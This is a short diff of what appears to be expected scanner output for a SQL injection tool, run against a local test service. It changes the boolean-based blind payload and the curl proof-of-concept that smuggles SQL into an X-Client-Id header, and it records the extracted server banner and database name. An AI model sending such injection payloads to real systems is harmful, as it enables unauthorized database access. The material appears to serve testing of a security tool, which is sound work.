@@ -5,10 +5,10 @@ $ sqlex -u http://127.0.0.1:8000/mysql/track -H 'X-Client-Id: 1*' -t B -b --flus
   Backend  : MySQL
   Technique: boolean-based blind
   Title    : AND boolean-based blind - WHERE or HAVING clause
-  Payload  :  AND 07682=7682
+  Payload  :  AND 05253=5253
   Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
 
-[POC] curl -sS -k -i -H 'X-Client-Id: 1 AND 07682=7682' 'http://127.0.0.1:8000/mysql/track'
+[POC] curl -sS -k -i -H 'X-Client-Id: 1 AND 05253=5253' 'http://127.0.0.1:8000/mysql/track'
 
 [INFO] banner: '8.4.11'
 [INFO] current database: 'shop'
